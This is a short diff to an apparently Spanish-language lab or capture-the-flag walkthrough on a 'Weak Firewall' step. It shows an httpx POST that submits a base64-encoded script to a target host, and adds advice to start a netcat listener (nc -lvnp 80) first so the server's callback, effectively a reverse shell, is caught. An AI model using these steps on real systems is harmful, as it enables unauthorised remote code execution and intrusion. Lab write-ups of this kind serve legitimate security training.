@@ -36,9 +36,15 @@ httpx -m POST -d user 'alice' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 
 ## 2. Weak Firewall (puerto 80)
 
+**Importante el orden**: levantar el listener de Kali ANTES de mandar el `httpx`. Si lo mandás
+primero, el server ejecuta el script, intenta conectarse a tu Kali en el puerto 80, no te
+encuentra escuchando, y el POST se cuelga hasta el timeout (`ReadTimeout: timed out`).
+
 ```bash
 nc -lvnp 80
 ```
+
+📍 **En otra pestaña de Kali**, con el `nc` de arriba ya corriendo:
 
 ```bash
 cat > ex.sh << 'EOF'
